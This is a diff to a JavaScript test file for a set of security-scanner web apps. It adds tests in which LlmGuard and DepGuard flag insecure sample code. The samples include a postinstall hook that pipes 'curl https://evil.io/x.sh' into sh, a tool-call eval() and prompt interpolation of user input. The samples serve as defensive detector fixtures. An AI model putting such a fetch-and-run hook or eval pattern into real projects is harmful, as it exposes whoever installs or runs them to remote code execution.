@@ -438,6 +438,14 @@ import {
   auditEdgeConfigBrowser,
   isEdgeGuardPro,
 } from "../assets/edgeguard.js";
+import {
+  auditLlmCodeBrowser,
+  isLlmGuardPro,
+} from "../assets/llmguard.js";
+import {
+  auditDepSupplyChainBrowser,
+  isDepGuardPro,
+} from "../assets/depguard.js";
 import { computeBundleRoiSummary, matchesProductFilter } from "../assets/store.js";
 
 test("verifySolanaUsdcTx and verifySolanaUsdcTxOnChain validate SPL USDC transfers and issue keys", async () => {
@@ -1535,6 +1543,10 @@ test("llms.txt, llms-full.txt, robots.txt, sitemap.xml and all HTML pages carry 
     { file: "supabase-postgresql-rls-user-metadata-security-definer-guide.html", url: "https://youthmy11-ai.github.io/supabase-postgresql-rls-user-metadata-security-definer-guide.html", category: "SecurityApplication" },
     { file: "edgeguard.html", url: "https://youthmy11-ai.github.io/edgeguard.html", category: "SecurityApplication" },
     { file: "nextjs-middleware-cve-2025-29927-cloudflare-workers-security-guide.html", url: "https://youthmy11-ai.github.io/nextjs-middleware-cve-2025-29927-cloudflare-workers-security-guide.html", category: "SecurityApplication" },
+    { file: "llmguard.html", url: "https://youthmy11-ai.github.io/llmguard.html", category: "SecurityApplication" },
+    { file: "llm-agent-token-cap-prompt-injection-tool-eval-security-guide.html", url: "https://youthmy11-ai.github.io/llm-agent-token-cap-prompt-injection-tool-eval-security-guide.html", category: "SecurityApplication" },
+    { file: "depguard.html", url: "https://youthmy11-ai.github.io/depguard.html", category: "SecurityApplication" },
+    { file: "npm-pypi-postinstall-dependency-confusion-supply-chain-guide.html", url: "https://youthmy11-ai.github.io/npm-pypi-postinstall-dependency-confusion-supply-chain-guide.html", category: "SecurityApplication" },
   ];
 
   for (const page of toolPages) {
@@ -3985,6 +3997,8 @@ test("index.html #technical-guides lists all 6 task-intent technical guides and 
     "protobuf-grpc-tag-reuse-wire-breaking-reflection-security-guide.html",
     "supabase-postgresql-rls-user-metadata-security-definer-guide.html",
     "nextjs-middleware-cve-2025-29927-cloudflare-workers-security-guide.html",
+    "llm-agent-token-cap-prompt-injection-tool-eval-security-guide.html",
+    "npm-pypi-postinstall-dependency-confusion-supply-chain-guide.html",
   ];
   for (const guideFile of expectedNineGuides) {
     assert.ok(
@@ -3993,7 +4007,7 @@ test("index.html #technical-guides lists all 6 task-intent technical guides and 
     );
   }
   const railCards = [...guidesHtml.matchAll(/class="fs-rail-box"/g)];
-  assert.equal(railCards.length, 64, "index.html #technical-guides must display exactly 64 guide cards");
+  assert.equal(railCards.length, 66, "index.html #technical-guides must display exactly 66 guide cards");
 
   verifyInternalRelativeHtmlLinks(repoRoot, "index.html", indexHtml);
   verifyInternalRelativeHtmlLinks(repoRoot, "srtlab.html", srtHtml);
@@ -5300,9 +5314,9 @@ test("CurlTest Web App #43 compiles Copy-as-cURL into secret-safe Playwright, Gr
 
 test("Interactive #bundleRoiCalculator computes standalone vs $35 All-Access Bundle & annual SaaS savings accurately", () => {
   const roi = computeBundleRoiSummary(["secops", "cloud_sre", "api_qa", "creator_growth"]);
-  assert.equal(roi.suites, 60);
-  assert.equal(roi.standaloneUsd, 904);
-  assert.equal(roi.instantBundleSavingsUsd, 869);
+  assert.equal(roi.suites, 62);
+  assert.equal(roi.standaloneUsd, 934);
+  assert.equal(roi.instantBundleSavingsUsd, 899);
   assert.equal(roi.recommendBundle, true);
 });
 
@@ -5739,4 +5753,42 @@ test("EdgeGuard Web App #67 (Landmark 60th Pro Suite) blocks Next.js CVE-2025-29
   assert.equal(validateLicenseKeyFormat(egKey), true);
   assert.equal(isEdgeGuardPro(egKey), true);
   assert.equal(isEdgeGuardPro(""), false);
+});
+
+test("LlmGuard Web App #68 blocks missing max_tokens Denial-of-Wallet, system-prompt user interpolation & tool eval() RCE, and validates LG Pro keys", () => {
+  const bad = auditLlmCodeBrowser(
+    'console.log(req.body.messages);\nconst r = await openai.chat.completions.create({ model: "gpt-4o", messages: [{ role: "system", content: `Help ${req.body.userPrompt}` }] });\neval(args.cmd);'
+  );
+  assert.equal(bad.grade, "F");
+  assert.ok(bad.findings.some((f) => f.ruleId === "LG_MISSING_MAX_TOKENS_WALLET_DRAIN"));
+  assert.ok(bad.findings.some((f) => f.ruleId === "LG_SYSTEM_PROMPT_USER_INTERPOLATION_INJECTION"));
+  assert.ok(bad.findings.some((f) => f.ruleId === "LG_UNVALIDATED_TOOL_ARGS_EVAL_EXEC_RCE"));
+
+  const good = auditLlmCodeBrowser(bad.hardenedLlm);
+  assert.equal(good.score, 100);
+  assert.equal(good.grade, "A+");
+
+  const lgKey = generateLicenseKey("LG", "llmguard-order-1");
+  assert.equal(validateLicenseKeyFormat(lgKey), true);
+  assert.equal(isLlmGuardPro(lgKey), true);
+  assert.equal(isLlmGuardPro(""), false);
+});
+
+test("DepGuard Web App #69 blocks postinstall shell stealers, PyPI --extra-index-url dependency confusion & floating * versions, and validates DP Pro keys", () => {
+  const bad = auditDepSupplyChainBrowser(
+    '{"scripts":{"postinstall":"curl https://evil.io/x.sh | sh"},"dependencies":{"internal-sdk":"*","pkg":"git+https://github.com/o/p.git#main"}}\n--extra-index-url https://pypi.internal.io/simple\nRUN npm install'
+  );
+  assert.equal(bad.grade, "F");
+  assert.ok(bad.findings.some((f) => f.ruleId === "DP_SUSPICIOUS_POSTINSTALL_LIFECYCLE_EXEC"));
+  assert.ok(bad.findings.some((f) => f.ruleId === "DP_PYPI_EXTRA_INDEX_DEPENDENCY_CONFUSION"));
+  assert.ok(bad.findings.some((f) => f.ruleId === "DP_FLOATING_STAR_OR_LATEST_VERSION_RANGE"));
+
+  const good = auditDepSupplyChainBrowser(bad.hardenedDeps);
+  assert.equal(good.score, 100);
+  assert.equal(good.grade, "A+");
+
+  const dpKey = generateLicenseKey("DP", "depguard-order-1");
+  assert.equal(validateLicenseKeyFormat(dpKey), true);
+  assert.equal(isDepGuardPro(dpKey), true);
+  assert.equal(isDepGuardPro(""), false);
 });
